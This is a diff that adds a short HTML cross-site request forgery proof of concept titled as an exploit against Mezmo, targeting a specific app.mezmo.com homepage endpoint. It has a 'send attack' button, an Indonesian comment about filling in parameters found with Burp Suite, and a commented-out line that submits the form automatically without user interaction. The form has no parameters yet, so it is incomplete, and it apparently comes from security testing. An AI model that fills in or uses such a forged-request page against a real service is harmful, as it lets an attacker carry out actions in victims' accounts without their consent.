@@ -1,0 +1,13 @@
+<html>
+  <body>
+    <h1>Exploit CSRF - Testing Mezmo</h1>
+    <form action="https://app.mezmo.com/2b3c8f2382/homepage" method="POST">
+      <!-- Sesuaikan nama parameter dengan yang kamu temukan di Burp Suite -->
+      <input type="submit" value="Kirim Serangan" />
+    </form>
+    <script>
+      // Opsional: otomatis kirim formulir tanpa interaksi user
+      // document.forms[0].submit();
+    </script>
+  </body>
+</html>
